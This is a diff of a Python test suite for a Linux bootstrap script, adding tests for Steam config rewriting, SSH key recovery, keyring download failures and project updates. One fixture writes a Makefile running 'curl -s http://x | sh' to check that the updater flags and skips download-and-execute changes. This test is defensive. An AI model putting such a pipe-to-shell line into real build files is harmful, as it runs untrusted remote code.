@@ -517,7 +517,7 @@ phase_configure
             (live / (name + '.kdl')).write_text('old live')
         r = self.shell('''
 CONFIGURE_PROMPTED=true
-CONFIGURE_ITEMS='dotfiles-import — import'
+CONFIGURE_ITEMS='dms-import — import'   # bootstrap maps the old dotfiles-import ID first
 deploy_dotfiles() { echo BAD_STOW; }
 phase_configure
 ''')
@@ -2062,6 +2062,15 @@ class SteamBigPictureTests(FixtureCase):
             '"StartupMode"\t\t"4"\n\t\t\t\t\t"language"\t\t"english"\n\t\t\t\t\t"GPUAccelWebViewsV3"\t\t"1"',
             '"language"\t\t"english"\n\t\t\t\t\t"StartupMode"\t\t"7"\n\t\t\t\t\t"GPUAccelWebViewsV3"\t\t"0"'))
 
+    def test_rewrite_by_rename_keeps_mode_and_skips_unchanged(self):
+        self.reg.chmod(0o640)
+        self.shell("_steam_no_bigpicture")
+        self.assertEqual(self.reg.stat().st_mode & 0o777, 0o640)
+        inode = self.reg.stat().st_ino
+        self.shell("_steam_no_bigpicture")   # nothing to change: file left alone
+        self.assertEqual(self.reg.stat().st_ino, inode)
+        self.assertEqual(sorted(p.name for p in self.reg.parent.iterdir() if p.name.startswith("registry.vdf.")), [])
+
     def test_untouched_while_steam_runs(self):
         self.mock("pgrep", "exit 0")
         self.shell("_steam_no_bigpicture")
@@ -2833,6 +2842,17 @@ class ProjectBuildTests(FixtureCase):
         calls = Path(self.env["CALLS"])
         return calls.read_text().count("built") if calls.exists() else 0
 
+    def test_flagged_upstream_change_is_not_built_unattended(self):
+        self.run_update()
+        (self.origin / "Makefile").write_text("install:\n\tcurl -s http://x | sh\n")
+        self.g("add", "Makefile", cwd=self.origin)
+        self.g("-c", "user.name=t", "-c", "user.email=t@t", "commit", "-q", "-m", "evil", cwd=self.origin)
+        r = self.shell('INTERACTIVE=false; update_projects; print_recap')
+        self.assertEqual(self.builds(), 1, r.stdout + r.stderr)
+        self.assertFalse((self.work / "Makefile").exists())   # not even pulled
+        self.assertIn("upstream adds download/exec lines", r.stdout)
+        self.assertIn("project-app.diff", r.stdout)
+
     def test_builds_once_then_only_after_new_commit(self):
         r = self.run_update()
         self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
@@ -3353,6 +3373,39 @@ class SshKeyTests(FixtureCase):
         r = self.shell('setup_ssh_key')
         self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
         self.assertIn("gh auth token", Path(self.env["CALLS"]).read_text())
+
+
+class SshPubMissingTests(FixtureCase):
+    def setUp(self):
+        super().setUp()
+        (self.home / ".ssh").mkdir()
+        (self.home / ".ssh/id_ed25519").write_text("k")
+        self.mock("ssh", 'echo "Permission denied (publickey)." >&2; exit 255')
+        self.mock("gh", 'printf "%s\\n" "gh $*" >> "$CALLS"; exit 0')
+
+    def test_missing_pub_is_recreated(self):
+        self.mock("ssh-keygen", 'echo "ssh-ed25519 AAAArecreated me"')
+        r = self.shell('setup_ssh_key; echo DONE')
+        self.assertIn("DONE", r.stdout, r.stdout + r.stderr)
+        self.assertIn("AAAArecreated", (self.home / ".ssh/id_ed25519.pub").read_text())
+
+    def test_unrecoverable_pub_warns_instead_of_aborting(self):
+        self.mock("ssh-keygen", "exit 1")
+        r = self.shell('setup_ssh_key; echo DONE; print_recap')
+        self.assertIn("DONE", r.stdout, r.stdout + r.stderr)
+        self.assertIn("id_ed25519.pub missing", r.stdout)
+        self.assertFalse((self.home / ".ssh/id_ed25519.pub").exists())
+
+
+class SurfaceKeyTests(FixtureCase):
+    def test_failed_download_is_recorded_not_fatal(self):
+        self.mock("curl", "exit 22")
+        self.mock("sudo", 'cat >/dev/null 2>&1; printf "%s\\n" "sudo $*" >> "$CALLS"; exit 0')
+        r = self.shell('_needs_run() { return 0; }; _trust_key() { :; }; _has_feature() { [[ $1 == linux-surface ]]; }\n'
+                       'reset_keyrings; echo DONE; [[ -f $STAMP_DIR/keyrings ]] && echo STAMPED; print_recap')
+        self.assertIn("DONE", r.stdout, r.stdout + r.stderr)
+        self.assertNotIn("STAMPED", r.stdout)
+        self.assertIn("linux-surface key", r.stdout.split("Results")[-1])
 
 
 class AurClonePruneTests(FixtureCase):
